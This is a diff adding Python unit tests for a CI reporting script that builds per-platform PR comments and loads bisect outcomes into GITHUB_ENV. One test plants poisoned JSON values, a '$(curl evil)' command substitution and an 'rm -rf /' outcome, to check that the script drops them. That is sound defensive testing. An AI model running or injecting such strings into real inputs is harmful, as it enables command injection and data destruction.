@@ -260,11 +260,102 @@ class CommentTitleTests(unittest.TestCase):
         body = comment_result.build_body(
             android_native="pass",
             expo_rn="pass",
-            detail={},
+            android_detail={},
+            expo_detail={},
         )
         self.assertIn("Expo Development Build", body)
         self.assertIn("Android native", body)
         self.assertNotIn("Expo Go", body)
+
+    def test_per_platform_diagnostics_are_not_collapsed(self) -> None:
+        body = comment_result.build_body(
+            android_native="fail",
+            expo_rn="pass",
+            android_detail={
+                "reported": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+                "argent_detail": "android argent failed",
+            },
+            expo_detail={
+                "reported": "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+                "argent_detail": "expo argent ok",
+            },
+        )
+        self.assertIn("### Android native", body)
+        self.assertIn("android argent failed", body)
+        self.assertIn("aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa", body)
+        self.assertIn("### Expo Development Build", body)
+        self.assertIn("expo argent ok", body)
+        self.assertIn("bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb", body)
+
+
+class LoadReportEnvTests(unittest.TestCase):
+    def test_picks_latest_attempt_and_validates_outcomes(self) -> None:
+        import load_report_env
+
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            run_id = "99"
+            older = root / f"test-bisect-report-expo_rn-{run_id}-1"
+            newer = root / f"test-bisect-report-expo_rn-{run_id}-2"
+            older.mkdir()
+            newer.mkdir()
+            (older / "outcomes-expo_rn.json").write_text(
+                json.dumps(
+                    {
+                        "paths_outcome": "success",
+                        "agent_outcome": "failure",
+                        "verify_outcome": "skipped",
+                    }
+                ),
+                encoding="utf-8",
+            )
+            (newer / "outcomes-expo_rn.json").write_text(
+                json.dumps(
+                    {
+                        "paths_outcome": "success",
+                        "agent_outcome": "success",
+                        "verify_outcome": "success",
+                        "evil": "$(curl evil)",
+                    }
+                ),
+                encoding="utf-8",
+            )
+            (newer / "test-bisect-expo-rn.json").write_text(
+                json.dumps({"platform": "expo_rn", "status": "pass"}),
+                encoding="utf-8",
+            )
+            # Poisoned outcome value must be dropped.
+            android = root / f"test-bisect-report-android_native-{run_id}-1"
+            android.mkdir()
+            (android / "outcomes-android_native.json").write_text(
+                json.dumps(
+                    {
+                        "paths_outcome": "success",
+                        "agent_outcome": "rm -rf /",
+                        "verify_outcome": "failure",
+                    }
+                ),
+                encoding="utf-8",
+            )
+
+            github_env = root / "github.env"
+            os.environ["REPORT_ROOT"] = str(root)
+            os.environ["GITHUB_RUN_ID"] = run_id
+            os.environ["GITHUB_ENV"] = str(github_env)
+            try:
+                self.assertEqual(load_report_env.main(), 0)
+            finally:
+                os.environ.pop("REPORT_ROOT", None)
+                os.environ.pop("GITHUB_RUN_ID", None)
+                os.environ.pop("GITHUB_ENV", None)
+
+            text = github_env.read_text(encoding="utf-8")
+            self.assertIn("AGENT_OUTCOME_EXPO_RN=success", text)
+            self.assertIn("VERIFY_OUTCOME_EXPO_RN=success", text)
+            self.assertIn("AGENT_OUTCOME_ANDROID_NATIVE=", text)
+            self.assertIn("VERIFY_OUTCOME_ANDROID_NATIVE=failure", text)
+            selected = root / "selected" / "test-bisect-expo-rn.json"
+            self.assertTrue(selected.is_file())
 
 
 class VerifyPackageEnvTests(unittest.TestCase):
